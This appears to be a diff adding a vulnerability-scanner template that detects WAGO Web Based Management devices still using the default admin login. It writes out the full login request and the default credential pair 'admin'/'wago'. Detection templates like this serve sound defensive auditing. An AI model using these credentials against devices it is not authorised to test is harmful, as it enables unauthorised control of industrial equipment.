@@ -1,0 +1,35 @@
+id: wago-webbased-default-login
+info:
+  name: WAGO Web based Management - Default Login
+  severity: high
+  tags:
+  - wago
+  - default-login
+  - vuln
+requests:
+- raw:
+  - 'POST /wbm/login.php HTTP/1.1
+
+    Host: {{Hostname}}
+
+    X-Requested-With: XMLHttpRequest
+
+    Origin: {{RootURL}}
+
+    Referer: {{RootURL}}/wbm/index.php
+
+
+    {"username":"admin","password":"wago"}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"username":"admin"'
+    - '"isDefaultPW":"1"'
+  - type: status
+    status:
+    - 200
